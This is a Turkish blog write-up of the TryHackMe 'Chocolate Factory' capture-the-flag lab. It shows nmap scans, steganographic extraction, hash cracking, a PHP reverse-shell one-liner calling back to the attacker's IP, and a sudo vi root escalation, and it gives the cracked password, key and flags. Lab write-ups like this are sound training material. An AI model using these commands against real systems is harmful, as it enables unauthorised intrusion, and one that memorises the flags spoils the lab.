@@ -1,0 +1,142 @@
+<!doctype html>
+<html lang="tr">
+
+<head>
+  <meta charset="UTF-8" />
+  <link rel="icon" type="image/x-icon" href="/favicon.ico" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Chocolate Factory Write-up | Gallipoli</title>
+  <meta name="description" content="Bu yazıda Tryhackme platformunda bulunan chocolate factory isimli ctfi çözeceğiz">
+  <meta name="robots" content="max-image-preview:large">
+  <meta name="author" content="Abdulkadir Kayacan">
+  <meta property="og:site_name" content="Gallipoli">
+  <meta property="og:locale" content="tr_TR">
+  <meta property="og:title" content="Chocolate Factory Write-up | Gallipoli">
+  <meta property="og:description" content="Bu yazıda Tryhackme platformunda bulunan chocolate factory isimli ctfi çözeceğiz">
+  <meta property="og:image" content="https://gallipoli.xyz/blogs/img/chocolatefactory-writeup/1.png">
+  <meta property="og:image:alt" content="Chocolate Factory Write-up">
+  <meta property="og:type" content="article">
+  <meta property="og:url" content="https://gallipoli.xyz/blog/chocolatefactory-writeup/">
+  <meta property="article:published_time" content="2026-10-28T08:26:04Z">
+  <meta name="twitter:card" content="summary_large_image">
+  <meta name="twitter:site" content="@Gallipolixyz">
+  <meta name="twitter:title" content="Chocolate Factory Write-up | Gallipoli">
+  <meta name="twitter:description" content="Bu yazıda Tryhackme platformunda bulunan chocolate factory isimli ctfi çözeceğiz">
+  <meta name="twitter:image" content="https://gallipoli.xyz/blogs/img/chocolatefactory-writeup/1.png">
+  <meta name="twitter:image:alt" content="Chocolate Factory Write-up">
+  <link rel="alternate" type="application/rss+xml" title="Gallipoli Cybersecurity Blog" href="/feed.xml">
+  <link rel="canonical" href="https://gallipoli.xyz/blog/chocolatefactory-writeup/">
+  <script id="page-structured-data" type="application/ld+json">{"@context":"https://schema.org","@graph":[{"@type":"Organization","@id":"https://gallipoli.xyz/#organization","name":"Gallipoli","alternateName":["Gallipolixyz","gallipoli.xyz"],"description":[{"@value":"Gallipoli (gallipoli.xyz) is a volunteer cybersecurity community that publishes Turkish and English articles, hosts online events, and offers learning tracks and career support.","@language":"en"},{"@value":"Gallipoli (gallipoli.xyz), Türkçe ve İngilizce yazılar yayımlayan, çevrim içi etkinlikler düzenleyen, eğitim alanları ve kariyer desteği sunan gönüllü bir siber güvenlik topluluğudur.","@language":"tr"}],"slogan":"A hacker saved my life","email":"contact@gallipoli.xyz","url":"https://gallipoli.xyz/","logo":"https://gallipoli.xyz/assets/GallipoliLogo.png","sameAs":["https://www.linkedin.com/company/gallipolixyz/","https://www.youtube.com/@gallipolixyz","https://www.instagram.com/gallipolixyz/","https://x.com/Gallipolixyz","https://t.me/gallipolixyz","https://github.com/gallipolixyz","https://kick.com/gallipolixyz"]},{"@type":"WebSite","@id":"https://gallipoli.xyz/#website","name":"Gallipoli","alternateName":["Gallipolixyz","gallipoli.xyz"],"url":"https://gallipoli.xyz/","publisher":{"@id":"https://gallipoli.xyz/#organization"},"inLanguage":["en","tr"]},{"@type":"WebPage","@id":"https://gallipoli.xyz/blog/chocolatefactory-writeup/#webpage","name":"Chocolate Factory Write-up","description":"Bu yazıda Tryhackme platformunda bulunan chocolate factory isimli ctfi çözeceğiz","url":"https://gallipoli.xyz/blog/chocolatefactory-writeup/","inLanguage":"tr","isPartOf":{"@id":"https://gallipoli.xyz/#website"},"mainEntity":{"@id":"https://gallipoli.xyz/blog/chocolatefactory-writeup/#article"},"breadcrumb":{"@id":"https://gallipoli.xyz/blog/chocolatefactory-writeup/#breadcrumb"}},{"@type":"BreadcrumbList","@id":"https://gallipoli.xyz/blog/chocolatefactory-writeup/#breadcrumb","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://gallipoli.xyz/"},{"@type":"ListItem","position":2,"name":"Blog","item":"https://gallipoli.xyz/blog/"},{"@type":"ListItem","position":3,"name":"Chocolate Factory Write-up","item":"https://gallipoli.xyz/blog/chocolatefactory-writeup/"}]},{"@type":"BlogPosting","@id":"https://gallipoli.xyz/blog/chocolatefactory-writeup/#article","url":"https://gallipoli.xyz/blog/chocolatefactory-writeup/","headline":"Chocolate Factory Write-up","description":"Bu yazıda Tryhackme platformunda bulunan chocolate factory isimli ctfi çözeceğiz","inLanguage":"tr","image":"https://gallipoli.xyz/blogs/img/chocolatefactory-writeup/1.png","keywords":["ctf","tryhackme","write-up"],"datePublished":"2026-10-28T08:26:04Z","author":{"@type":"Person","name":"Abdulkadir Kayacan"},"publisher":{"@id":"https://gallipoli.xyz/#organization"},"mainEntityOfPage":{"@id":"https://gallipoli.xyz/blog/chocolatefactory-writeup/#webpage"}}]}</script>
+  <!-- Google tag (gtag.js) -->
+  <script async src="https://www.googletagmanager.com/gtag/js?id=G-QWGSJB3DHZ"></script>
+  <script>
+    window.dataLayer = window.dataLayer || [];
+    function gtag() { dataLayer.push(arguments); }
+    gtag('js', new Date());
+
+    gtag('config', 'G-QWGSJB3DHZ', { send_page_view: false });
+  </script>
+  <script type="module" crossorigin src="/assets/index-DRYgEn3J.js"></script>
+  <link rel="modulepreload" crossorigin href="/assets/animations-BvHTwIYM.js">
+  <link rel="modulepreload" crossorigin href="/assets/vendor-CJi6exXm.js">
+  <link rel="modulepreload" crossorigin href="/assets/icons-DwQ1p4Bw.js">
+  <link rel="stylesheet" crossorigin href="/assets/index-CpLkmWVE.css">
+</head>
+
+<body>
+  <div id="root"><div class="min-h-screen bg-black text-white"><nav aria-label="Main navigation" lang="en" class="mx-auto flex max-w-5xl flex-wrap gap-4 px-5 pt-5"><a class="underline" href="/">Home</a><a class="underline" href="/about/">About</a><a class="underline" href="/programs/">Programs</a><a class="underline" href="/events/">Events</a><a class="underline" href="/blog/">Blog</a><a class="underline" href="/teams/">Team</a><a class="underline" href="/contact/">Contact</a></nav><main id="main-content" class="mx-auto w-full max-w-5xl px-5 py-10"><nav aria-label="Breadcrumb" class="mb-5"><ol><li><a class="underline" href="/">Home</a></li><li><a class="underline" href="/blog/">Blog</a></li><li aria-current="page">Chocolate Factory Write-up</li></ol></nav><article class="prose prose-invert max-w-none break-words"><header><h1>Chocolate Factory Write-up</h1><p>Abdulkadir Kayacan · <time datetime="2026-10-28T08:26:04Z">28 Ekim 2026</time></p></header><p>Bugün sizlerle beraber TryHackme’de bulunan Chocolate Factory isimli ctf odasını çözeceğiz.</p>
+<p><img src="/blogs/img/chocolatefactory-writeup/1.png" alt="" loading="lazy" decoding="async"/></p>
+<p>İlk olarak hedef makinede nmap taraması yapalım.</p>
+<p><img src="/blogs/img/chocolatefactory-writeup/2.png" alt="" loading="lazy" decoding="async"/></p>
+<p><strong>Komut:</strong> <code>nmap -p- 10.112.166.82</code></p>
+<ul>
+<li>-p- parametresi tüm portları taramamızı sağlar.</li>
+</ul>
+<p>Nmap çıktısına baktığımızda pek çok portun açık olduğunu görüyoruz.</p>
+<p>Taramayı birkaç işe yarayacağını düşündüğüm porta indirgiyorum.</p>
+<p><img src="/blogs/img/chocolatefactory-writeup/3.png" alt="" loading="lazy" decoding="async"/></p>
+<p><strong>Komut:</strong> <code>nmap -sV -sC -p 21,22,80 10.112.166.82</code></p>
+<ul>
+<li>
+<p>-sV parametresini port versiyon bilgisi almak için kullandık</p>
+</li>
+<li>
+<p>-sC parametresini portlarda varsayılan scriptlerle tarama yapmak için kullandık.</p>
+</li>
+<li>
+<p>-p parametresi ile taramak istediğimiz portları belirttik.</p>
+</li>
+</ul>
+<p>Burda port 21 de bulunan ftp servisine anonymous giriş olduğunu öğrendik.</p>
+<p><img src="/blogs/img/chocolatefactory-writeup/4.png" alt="" loading="lazy" decoding="async"/></p>
+<p>Başarılı bir şekilde ftpden giriş yaptık.</p>
+<p><img src="/blogs/img/chocolatefactory-writeup/5.png" alt="" loading="lazy" decoding="async"/></p>
+<p>Burda ftp sunucusunda olan dosyaları listelediğimizde gum_room.jpg isimli bir resim dosyası ile karşılaştık ve bilgisayarımıza indirdik.</p>
+<p>Bu noktada ilk aklıma gelen resim dosyasına bir veri gizlendiğiydi ve haklıydım.</p>
+<p><img src="/blogs/img/chocolatefactory-writeup/6.png" alt="" loading="lazy" decoding="async"/></p>
+<p><strong>Komut:</strong> <code>steghide extract -sf gum_room.jpg</code></p>
+<ul>
+<li>
+<p>“extract” alt komutunu dosya çıkarmak için kullandık.</p>
+</li>
+<li>
+<p>-sf parametresini dosya belirtmek için kullandık.</p>
+</li>
+</ul>
+<p>Resme gizlenen dosyayı çıkardım.</p>
+<p><img src="/blogs/img/chocolatefactory-writeup/7.png" alt="" loading="lazy" decoding="async"/></p>
+<p>Dosyanın içeriğini okuduğumda şifrelenmiş bir veri karşıma çıktı.</p>
+<p>Aklıma ilk gelen şey bunun bir base64 ile kodlanmış bir veri olduğuydu ve base64 kullanarak decode etmeyi denedim.</p>
+<p><img src="/blogs/img/chocolatefactory-writeup/8.png" alt="" loading="lazy" decoding="async"/></p>
+<p>Ve bingo.</p>
+<p>Çıktı bana /etc/shadow formatını hatırlattı.</p>
+<p>Burda bizim için kritik olabilecek bir şey keşfettim.</p>
+<p><img src="/blogs/img/chocolatefactory-writeup/9.png" alt="" loading="lazy" decoding="async"/></p>
+<p>“charlie” kullanıcısına ait parola hashi</p>
+<p>Şimdi sıra bu parola hashini kırmakta önce hash değerini hash.txt isimli bir dosyaya yapıştırdım.</p>
+<p>Sonra john aracını kırarak charlie kullanıcısının parolasını buldum.</p>
+<p><strong>Parola:</strong> cn7824</p>
+<p>Daha önce yaptığımız nmap taramasında 80 portunda bir web sunucusu çalıştığını görmüştük oraya bakalım.</p>
+<p><img src="/blogs/img/chocolatefactory-writeup/10.png" alt="" loading="lazy" decoding="async"/></p>
+<p>Burada daha önce bulduğumuz kullanıcı adı ve şifreyi kullanarak giriş yaptım.</p>
+<p>Ardından beni bir komut çalıştırma sayfası karşıladı.</p>
+<p><img src="/blogs/img/chocolatefactory-writeup/11.png" alt="" loading="lazy" decoding="async"/></p>
+<p>Burda bir reverse shell bağlantısı kurmayı düşündüm.</p>
+<p>Kendi terminalimde 4444 portunu dinleyen bir dinleyici başlattım.</p>
+<p><img src="/blogs/img/chocolatefactory-writeup/12.png" alt="" loading="lazy" decoding="async"/></p>
+<p><strong>Komut:</strong> <code>nc -lvnp 4444</code></p>
+<p>Ardından websitesindeki komut çalıştırma kısmından bir php reverse shell bağlantısı başlattım</p>
+<p><img src="/blogs/img/chocolatefactory-writeup/13.png" alt="" loading="lazy" decoding="async"/></p>
+<p><strong>Komut:</strong> <code>php -r ‘$sock=fsockopen(“10.112.73.4”,4444);exec(“/bin/bash -i &lt;&amp;3 &gt;&amp;3 2&gt;&amp;3”);’</code></p>
+<p><img src="/blogs/img/chocolatefactory-writeup/14.png" alt="" loading="lazy" decoding="async"/></p>
+<p>Reverse shell bağlantısı sağladık.</p>
+<p>Charlie’nin home dizinini incelerken teleport adında ilgi çekici bir dosya buldum ve içeriğini okudum.</p>
+<p><img src="/blogs/img/chocolatefactory-writeup/15.png" alt="" loading="lazy" decoding="async"/></p>
+<p>Bu bir rsa private key.</p>
+<p>Bu rsa private key charlie kullanıcısına ait ve bu dosyayı kullanarak charlie kullanıcısı olarak girebileceğiz.</p>
+<p>Bunun için bu private keyi kendi bilgisyarıma kopyaladım ve izinleri ayarladım(dosya fazla izne sahipse hata veriyor.).</p>
+<p>Ardından ssh üzerinden charlie olarak giriş yaptık.</p>
+<p><img src="/blogs/img/chocolatefactory-writeup/16.png" alt="" loading="lazy" decoding="async"/></p>
+<p>Charlie’nin home dizininden user flag’i aldık.</p>
+<p><img src="/blogs/img/chocolatefactory-writeup/17.png" alt="" loading="lazy" decoding="async"/></p>
+<p><strong>User Flag:</strong> <code>flag{cd5509042371b34e4826e4838b522d2e}</code></p>
+<p>Şimdi sırada root flag var. Bunun için root yetkisi elde etmemiz lazım.</p>
+<p><img src="/blogs/img/chocolatefactory-writeup/18.png" alt="" loading="lazy" decoding="async"/></p>
+<p>“sudo -l” komutunu yazdığımda beni ilginç bir şey karşıladı. “vi” komutunu sudo ile root yekisi ile çalıştırabiliyordum. Gtfobins’ten root shell’i nasıl alırım diye baktım.</p>
+<p><img src="/blogs/img/chocolatefactory-writeup/19.png" alt="" loading="lazy" decoding="async"/></p>
+<p><strong>Komut:</strong> <code>sudo vi -c ‘:!/bin/bash’ /dev/null</code></p>
+<p>Artık root kullanıcısı olduk.</p>
+<p>Root kullanıcısının home dizininden gene ilginç bir dosya buldum ve “cat” komutu ile içeriğini inceledim.</p>
+<p><img src="/blogs/img/chocolatefactory-writeup/20.png" alt="" loading="lazy" decoding="async"/></p>
+<p>Bu scriptte doğru key’i girince script bize root flag’i verecek.</p>
+<p>Şimdiye kadar token’ı bulamamıştım bu yüzden bu noktada biraz takıldım. Sonra nmap taramasında diğer portları da detaylı taramaya karar verdim ve bir portta aradığımı buldum.</p>
+<p>Daha önceki yaptığımız nmap taramasında açık olan 113 portunda daha kapsamlı tarama yapınca bize bir ipucu veriyor.</p>
+<p><img src="/blogs/img/chocolatefactory-writeup/21.png" alt="" loading="lazy" decoding="async"/></p>
+<p>İlgili linke gidip dosyayı indirdim.</p>
+<p>Dosya bir hayli karmaşıktı bu yüzden “strings” komutu ile stringleri ayıkladım.</p>
+<p><strong>Key:</strong> <code>b’-VkgXhFf6sAEcAwrC6YR-SZbiuSb8ABXeQuvhcGSQzY=’</code></p>
+<p>İlgili scripti çalıştırıp key’i girince bize root flag’ı veriyor.</p>
+<p><strong>Root Flag:</strong> <code>flag{cec59161d338fef787fcb4e296b42124}</code></p></article><section class="mt-8" id="related-articles"><h2 class="text-2xl font-bold">İlgili yazılar</h2><ul><li><a class="underline" href="/blog/library-writeup/">Library Write-up</a></li><li><a class="underline" href="/blog/tryhackme-wgel/">TryHackMe — Wgel Writeup</a></li><li><a class="underline" href="/blog/easypeasy-writeup/">TryHackMe - EasyPeasy CTF Write-up</a></li></ul></section><p class="mt-6"><a class="underline" href="/blog/">Tüm yazılar</a></p></main></div></div><script id="initial-article" type="application/json">{"slug":"chocolatefactory-writeup","content":"Bugün sizlerle beraber TryHackme’de bulunan Chocolate Factory isimli ctf odasını çözeceğiz.\n\n![](/blogs/img/chocolatefactory-writeup/1.png)\n\n\nİlk olarak hedef makinede nmap taraması yapalım.\n\n![](/blogs/img/chocolatefactory-writeup/2.png)\n\n\n**Komut:** `nmap -p- 10.112.166.82`\n\n* -p- parametresi tüm portları taramamızı sağlar.\n\nNmap çıktısına baktığımızda pek çok portun açık olduğunu görüyoruz.\n\nTaramayı birkaç işe yarayacağını düşündüğüm porta indirgiyorum.\n\n![](/blogs/img/chocolatefactory-writeup/3.png)\n\n**Komut:** `nmap -sV -sC -p 21,22,80 10.112.166.82`\n\n* -sV parametresini port versiyon bilgisi almak için kullandık\n\n* -sC parametresini portlarda varsayılan scriptlerle tarama yapmak için kullandık.\n\n* -p parametresi ile taramak istediğimiz portları belirttik.\n\nBurda port 21 de bulunan ftp servisine anonymous giriş olduğunu öğrendik.\n\n![](/blogs/img/chocolatefactory-writeup/4.png)\n\nBaşarılı bir şekilde ftpden giriş yaptık.\n\n![](/blogs/img/chocolatefactory-writeup/5.png)\n\nBurda ftp sunucusunda olan dosyaları listelediğimizde gum_room.jpg isimli bir resim dosyası ile karşılaştık ve bilgisayarımıza indirdik.\n\nBu noktada ilk aklıma gelen resim dosyasına bir veri gizlendiğiydi ve haklıydım.\n\n![](/blogs/img/chocolatefactory-writeup/6.png)\n\n**Komut:** `steghide extract -sf gum_room.jpg`\n\n* “extract” alt komutunu dosya çıkarmak için kullandık.\n\n* -sf parametresini dosya belirtmek için kullandık.\n\nResme gizlenen dosyayı çıkardım.\n\n![](/blogs/img/chocolatefactory-writeup/7.png)\n\nDosyanın içeriğini okuduğumda şifrelenmiş bir veri karşıma çıktı.\n\nAklıma ilk gelen şey bunun bir base64 ile kodlanmış bir veri olduğuydu ve base64 kullanarak decode etmeyi denedim.\n\n![](/blogs/img/chocolatefactory-writeup/8.png)\n\nVe bingo.\n\nÇıktı bana /etc/shadow formatını hatırlattı.\n\nBurda bizim için kritik olabilecek bir şey keşfettim.\n\n![](/blogs/img/chocolatefactory-writeup/9.png)\n\n“charlie” kullanıcısına ait parola hashi\n\nŞimdi sıra bu parola hashini kırmakta önce hash değerini hash.txt isimli bir dosyaya yapıştırdım.\n\nSonra john aracını kırarak charlie kullanıcısının parolasını buldum.\n\n**Parola:** cn7824\n\nDaha önce yaptığımız nmap taramasında 80 portunda bir web sunucusu çalıştığını görmüştük oraya bakalım.\n\n![](/blogs/img/chocolatefactory-writeup/10.png)\n\nBurada daha önce bulduğumuz kullanıcı adı ve şifreyi kullanarak giriş yaptım.\n\nArdından beni bir komut çalıştırma sayfası karşıladı.\n\n![](/blogs/img/chocolatefactory-writeup/11.png)\n\nBurda bir reverse shell bağlantısı kurmayı düşündüm.\n\nKendi terminalimde 4444 portunu dinleyen bir dinleyici başlattım.\n\n![](/blogs/img/chocolatefactory-writeup/12.png)\n\n**Komut:** `nc -lvnp 4444`\n\nArdından websitesindeki komut çalıştırma kısmından bir php reverse shell bağlantısı başlattım\n\n![](/blogs/img/chocolatefactory-writeup/13.png)\n\n**Komut:** `php -r ‘$sock=fsockopen(“10.112.73.4”,4444);exec(“/bin/bash -i \u003c&3 >&3 2>&3”);’`\n\n![](/blogs/img/chocolatefactory-writeup/14.png)\n\nReverse shell bağlantısı sağladık.\n\nCharlie’nin home dizinini incelerken teleport adında ilgi çekici bir dosya buldum ve içeriğini okudum.\n\n![](/blogs/img/chocolatefactory-writeup/15.png)\n\nBu bir rsa private key.\n\nBu rsa private key charlie kullanıcısına ait ve bu dosyayı kullanarak charlie kullanıcısı olarak girebileceğiz.\n\nBunun için bu private keyi kendi bilgisyarıma kopyaladım ve izinleri ayarladım(dosya fazla izne sahipse hata veriyor.).\n\nArdından ssh üzerinden charlie olarak giriş yaptık.\n\n![](/blogs/img/chocolatefactory-writeup/16.png)\n\nCharlie’nin home dizininden user flag’i aldık.\n\n![](/blogs/img/chocolatefactory-writeup/17.png)\n\n**User Flag:** `flag{cd5509042371b34e4826e4838b522d2e}`\n\nŞimdi sırada root flag var. Bunun için root yetkisi elde etmemiz lazım.\n\n![](/blogs/img/chocolatefactory-writeup/18.png)\n\n“sudo -l” komutunu yazdığımda beni ilginç bir şey karşıladı. “vi” komutunu sudo ile root yekisi ile çalıştırabiliyordum. Gtfobins’ten root shell’i nasıl alırım diye baktım.\n\n![](/blogs/img/chocolatefactory-writeup/19.png)\n\n**Komut:** `sudo vi -c ‘:!/bin/bash’ /dev/null`\n\nArtık root kullanıcısı olduk.\n\nRoot kullanıcısının home dizininden gene ilginç bir dosya buldum ve “cat” komutu ile içeriğini inceledim.\n\n![](/blogs/img/chocolatefactory-writeup/20.png)\n\nBu scriptte doğru key’i girince script bize root flag’i verecek.\n\nŞimdiye kadar token’ı bulamamıştım bu yüzden bu noktada biraz takıldım. Sonra nmap taramasında diğer portları da detaylı taramaya karar verdim ve bir portta aradığımı buldum.\n\nDaha önceki yaptığımız nmap taramasında açık olan 113 portunda daha kapsamlı tarama yapınca bize bir ipucu veriyor.\n\n![](/blogs/img/chocolatefactory-writeup/21.png)\n\nİlgili linke gidip dosyayı indirdim.\n\nDosya bir hayli karmaşıktı bu yüzden “strings” komutu ile stringleri ayıkladım.\n\n**Key:** `b’-VkgXhFf6sAEcAwrC6YR-SZbiuSb8ABXeQuvhcGSQzY=’`\n\nİlgili scripti çalıştırıp key’i girince bize root flag’ı veriyor.\n\n**Root Flag:** `flag{cec59161d338fef787fcb4e296b42124}`"}</script>
+</body>
+
+</html>
